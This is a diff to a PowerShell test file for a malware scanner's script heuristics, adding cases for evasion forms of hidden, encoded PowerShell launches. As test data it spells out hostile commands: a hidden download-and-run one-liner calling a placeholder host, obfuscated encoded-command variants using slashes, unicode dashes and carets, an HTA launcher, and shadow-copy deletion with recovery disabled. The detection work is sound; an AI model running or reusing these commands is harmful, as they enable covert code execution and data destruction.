@@ -265,6 +265,27 @@ try{
 Assert-That ((Get-HeurThreat 'run.bat' $A.GetBytes($ps+' -nop -w hid'+'den -c "IE'+'X (New-Object Net.Web'+'Client).Download'+'String(''http://x.test/a'')"')) -eq 'Heuristic.Suspicious.Script') 'A hidden download-and-run one-liner is suspicious.'
 Assert-That ((Get-HeurThreat 'enc.cmd' $A.GetBytes($ps+' -NoProfile -WindowStyle Hid'+'den -e'+'nc '+('QQBCAEMA'*10))) -eq 'Heuristic.Suspicious.Script') 'A hidden encoded PowerShell command is suspicious.'
 Assert-That ((Get-HeurThreat 'encq.cmd' $A.GetBytes($ps+' -NoP -W Hid'+'den -E'+'nc "'+('QQBCAEMA'*10)+'"')) -eq 'Heuristic.Suspicious.Script') 'A hidden encoded command in quotes is suspicious too (5.28.8).'
+# 5.28.8 (GitHub #58): forms that were missed. A hidden window plus an encoded command on one line is enough (no -nop);
+# "/" and en / em dashes work as PowerShell's option dash (UTF-8 or an ANSI-saved file); cmd drops carets.
+$b64=('QQBCAEMA'*10); $U8=New-Object Text.UTF8Encoding $false; $W1252=[Text.Encoding]::GetEncoding(1252); $en=[char]0x2013; $em=[char]0x2014
+$s58=[ordered]@{
+    'P04 page.hta'=$A.GetBytes('<script>new ActiveXObject("WScript.Shell").Run("'+$ps+' -w hid'+'den -e'+'nc '+$b64+'",0);</script>')
+    'P08 slash.cmd'=$A.GetBytes($ps+' /w hid'+'den /e'+'nc '+$b64)
+    'P09 endash.cmd'=$U8.GetBytes((('{0} {1}w hid'+'den {1}e'+'nc {2}') -f $ps,$en,$b64))
+    'P09 emdash.ps1'=$U8.GetBytes((('Start-Process {0} -ArgumentList ''{1}NoP {1}w hid'+'den {1}e'+'c {2}''') -f $ps,$em,$b64))
+    'P09 ansidash.cmd'=$W1252.GetBytes((('{0} {1}w hid'+'den {1}e'+'nc {2}') -f $ps,$en,$b64))
+    'P10 caret.bat'=$A.GetBytes('@echo off'+"`r`n"+'p^ow'+'ershell -w h^id'+'den -e^n'+'c '+$b64)
+}
+foreach($k in $s58.Keys){ Assert-That ((Get-HeurThreat ($k.Split(' ')[1]) $s58[$k]) -eq 'Heuristic.Suspicious.Script') ('#58 {0} is suspicious.' -f $k) }
+$n58=[ordered]@{
+    'setup.cmd'=$A.GetBytes($ps+' -ec '+$b64)                                                     # installers run encoded commands openly
+    'copy.bat'=$A.GetBytes('xcopy /e /i C:\src C:\dst'+"`r`n"+$ps+' -nop -c "Get-Date"')
+    'echo.bat'=$A.GetBytes('echo 5 ^> 3'+"`r`n"+'echo Run ^"'+$ps+'^" yourself')
+    'fetch.ps1'=$A.GetBytes($ps+' -w hid'+'den -c "Get-Content C:\x\'+$b64+'.txt"')
+    'notes.cmd'=$U8.GetBytes((('rem {0} {1} options: {1}w hid'+'den hides the window') -f $ps,$en))
+    'url.cmd'=$A.GetBytes($ps+' -w hid'+'den -c "Start https://x.test/e'+'nc/'+$b64+'"')
+}
+foreach($k in $n58.Keys){ Assert-That ((Get-HeurThreat $k $n58[$k]) -eq '') ('#58 normal look-alike {0} is not flagged.' -f $k) }
 Assert-That ((Get-HeurThreat 'wipe.bat' $A.GetBytes('vss'+'admin dele'+'te shad'+'ows /all /quiet'+"`r`n"+'bcd'+'edit /set {default} recovery'+'enabled no')) -eq 'Heuristic.Suspicious.Script') 'Deleting shadow copies and recovery is suspicious.'
 Assert-That ((Get-HeurThreat 'install.ps1' $A.GetBytes('irm https://get.scoop.sh | i'+'ex')) -eq '') 'A well-known installer one-liner alone is not suspicious.'
 Assert-That ((Get-HeurThreat 'admin.ps1' $A.GetBytes("Invoke-WebRequest -Uri `$u -OutFile `$f`r`nStart-Process `$f -Wait")) -eq '') 'Downloading on one line and starting on another is not suspicious.'
